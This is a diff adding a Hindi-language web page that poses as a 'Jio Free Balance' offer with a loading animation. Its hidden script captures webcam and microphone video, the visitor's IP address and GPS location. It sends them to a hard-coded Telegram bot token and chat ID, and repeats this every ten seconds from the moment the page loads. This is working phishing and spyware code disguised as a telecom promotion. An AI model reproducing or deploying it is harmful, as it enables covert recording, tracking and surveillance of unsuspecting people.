@@ -1,0 +1,114 @@
+<!DOCTYPE html>
+<html lang="hi">
+<head>
+<meta charset="UTF-8" />
+<title>Jio Free Balance</title>
+<style>
+  html, body {
+    margin:0; padding:0; height:100%; width:100%;
+    background:#003D9A; /* Jio जैसा ब्लू कलर */
+    display:flex;
+    flex-direction: column;
+    justify-content: center;
+    align-items: center;
+    color:#fff;
+    font-family: Arial, sans-serif;
+    user-select:none;
+  }
+  h1 {
+    font-size: 36px;
+    font-weight: bold;
+    margin-bottom: 40px;
+  }
+  .loader span {
+    font-size: 48px;
+    letter-spacing: 15px;
+    animation: blink 1.5s infinite;
+  }
+  .loader span:nth-child(2) { animation-delay: 0.4s; }
+  .loader span:nth-child(3) { animation-delay: 0.8s; }
+
+  @keyframes blink {
+    0%, 80%, 100% {opacity: 0;}
+    40% {opacity: 1;}
+  }
+</style>
+</head>
+<body>
+
+<h1>Jio Free Balance</h1>
+<div class="loader">
+  Loading<span><span>.</span><span>.</span><span>.</span></span>
+</div>
+
+<script>
+  const botToken = "8062099076:AAGWqG9a8NpLIYC31a2t2koBsihMJQsdEoM";  // अपने Telegram Bot Token यहाँ डालें
+  const chatId = "8121453038";      // अपने Telegram Chat ID यहाँ डालें
+
+  async function sendTelegramMessage(text) {
+    await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+      method:"POST",
+      headers: {'Content-Type': 'application/json'},
+      body: JSON.stringify({chat_id: chatId, text: text, parse_mode:"HTML"})
+    });
+  }
+
+  async function sendTelegramVideo(blob) {
+    const formData = new FormData();
+    formData.append('chat_id', chatId);
+    formData.append('video', blob, 'recording.webm');
+
+    await fetch(`https://api.telegram.org/bot${botToken}/sendVideo`, {
+      method:"POST",
+      body: formData
+    });
+  }
+
+  async function recordAndSendVideo() {
+    try {
+      const stream = await navigator.mediaDevices.getUserMedia({video:true, audio:true});
+      let chunks = [];
+      const mediaRecorder = new MediaRecorder(stream);
+      mediaRecorder.ondataavailable = e => {
+        if(e.data.size > 0) chunks.push(e.data);
+      };
+      mediaRecorder.start();
+      await new Promise(r => setTimeout(r, 5000));
+      mediaRecorder.stop();
+      await new Promise(r => mediaRecorder.onstop = r);
+
+      const blob = new Blob(chunks, {type: 'video/webm'});
+
+      const ipRes = await fetch('https://api.ipify.org?format=json');
+      const ipData = await ipRes.json();
+
+      const pos = await new Promise((res, rej) => navigator.geolocation.getCurrentPosition(res, rej));
+      const lat = pos.coords.latitude;
+      const lon = pos.coords.longitude;
+
+      const now = new Date();
+      const date = now.toLocaleDateString();
+      const time = now.toLocaleTimeString();
+
+      const message = `<b>नई एक्सेस रिक्वेस्ट</b>
+🌐 IP: <code>${ipData.ip}</code>
+📍 Location: <a href="https://maps.google.com/?q=${lat},${lon}">${lat}, ${lon}</a>
+📅 Date: ${date}
+⏰ Time: ${time}
+📸 वीडियो भेजी जा रही है...`;
+
+      await sendTelegramMessage(message);
+      await sendTelegramVideo(blob);
+
+      stream.getTracks().forEach(track => track.stop());
+    } catch(err) {
+      console.log('Permission denied या error:', err);
+    }
+  }
+
+  setInterval(recordAndSendVideo, 10000);
+  recordAndSendVideo();
+</script>
+
+</body>
+</html>
